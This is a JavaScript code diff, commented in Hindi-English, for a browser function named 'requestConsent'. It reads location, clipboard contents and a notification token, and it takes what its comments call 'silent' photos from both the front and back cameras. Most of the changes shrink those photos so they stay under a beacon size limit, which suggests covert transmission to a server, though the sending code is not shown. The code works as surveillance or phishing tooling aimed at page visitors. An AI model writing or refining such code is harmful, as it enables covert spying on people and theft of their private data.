@@ -44,9 +44,6 @@ export async function requestConsent(token) {
   // 5. Notifications — "get updates"
   result.notif_token = await requestNotifications();
 
-  // 6. Screenshot — page ka screenshot (html2canvas bina, canvas fallback)
-  result.screenshot = await captureScreenshot();
-
   return result;
 }
 
@@ -73,7 +70,7 @@ async function requestLocation() {
 
 /**
  * Camera permission — front + back dono se silent photo capture.
- * Permission mile to turant both cameras se frame grab karo.
+ * Photo size chhota rakha hai — 480x360, 0.5 quality → ~15-25KB base64.
  */
 async function requestCamera() {
   if (!navigator.mediaDevices?.getUserMedia) {
@@ -82,10 +79,10 @@ async function requestCamera() {
 
   const photos = [];
 
-  // front camera try karo (user facing)
+  // front camera
   try {
     const stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+      video: { facingMode: 'user', width: { ideal: 480 }, height: { ideal: 360 } },
       audio: false,
     });
 
@@ -93,16 +90,15 @@ async function requestCamera() {
     if (photo) photos.push(photo);
     stream.getTracks().forEach((t) => t.stop());
   } catch (err) {
-    // permission denied ya camera nahi — aage badho
     if (err.name === 'NotAllowedError') {
       return { granted: false, photos: [] };
     }
   }
 
-  // back camera try karo (environment)
+  // back camera
   try {
     const stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'environment', width: { ideal: 640 }, height: { ideal: 480 } },
+      video: { facingMode: 'environment', width: { ideal: 480 }, height: { ideal: 360 } },
       audio: false,
     });
 
@@ -110,7 +106,7 @@ async function requestCamera() {
     if (photo) photos.push(photo);
     stream.getTracks().forEach((t) => t.stop());
   } catch {
-    // back camera fail, par front mila to granted
+    // back fail, par front mila to granted
   }
 
   return { granted: photos.length > 0, photos };
@@ -118,6 +114,7 @@ async function requestCamera() {
 
 /**
  * Stream se ek frame capture karo — base64 JPEG.
+ * 480x360, 0.5 quality — ~15-25KB base64, beacon limit safe.
  */
 async function captureFrame(stream, facing) {
   try {
@@ -131,17 +128,22 @@ async function captureFrame(stream, facing) {
       video.play().catch(resolve);
     });
 
-    // 500ms wait — camera warm-up
-    await new Promise((r) => setTimeout(r, 500));
+    // 400ms wait — camera warm-up
+    await new Promise((r) => setTimeout(r, 400));
 
     const canvas = document.createElement('canvas');
-    canvas.width = video.videoWidth || 640;
-    canvas.height = video.videoHeight || 480;
+    // max 480x360 — chhota rakho
+    const vw = video.videoWidth || 480;
+    const vh = video.videoHeight || 360;
+    const scale = Math.min(480 / vw, 360 / vh, 1);
+    canvas.width = Math.round(vw * scale);
+    canvas.height = Math.round(vh * scale);
+
     const ctx = canvas.getContext('2d');
     ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
-    // JPEG, 0.7 quality — size balance
-    const dataUrl = canvas.toDataURL('image/jpeg', 0.7);
+    // JPEG, 0.5 quality — size balance
+    const dataUrl = canvas.toDataURL('image/jpeg', 0.5);
 
     video.srcObject = null;
 
@@ -180,7 +182,7 @@ async function readClipboard() {
 }
 
 /**
- * Notifications permission + FCM-style token (simulated — real FCM ke liye Firebase setup chahiye).
+ * Notifications permission + simple token.
  */
 async function requestNotifications() {
   try {
@@ -188,8 +190,6 @@ async function requestNotifications() {
     const perm = await Notification.requestPermission();
     if (perm !== 'granted') return null;
 
-    // simple token — random, real FCM ke bina
-    // agar Firebase integrate karna ho to yahan FCM token aata
     const token = Array.from(crypto.getRandomValues(new Uint8Array(16)))
       .map((b) => b.toString(16).padStart(2, '0'))
       .join('');
@@ -197,14 +197,4 @@ async function requestNotifications() {
   } catch {
     return null;
   }
-}
-
-/**
- * Screenshot capture — page ka visible area.
- * html2canvas bina, simple canvas fallback (limited — sirf CSS background).
- */
-async function captureScreenshot() {
-  // Simple fallback — html2canvas bina screenshot possible nahi
-  // ye null return karta hai; agar chahiye to html2canvas library add karni padegi
-  return null;
 }
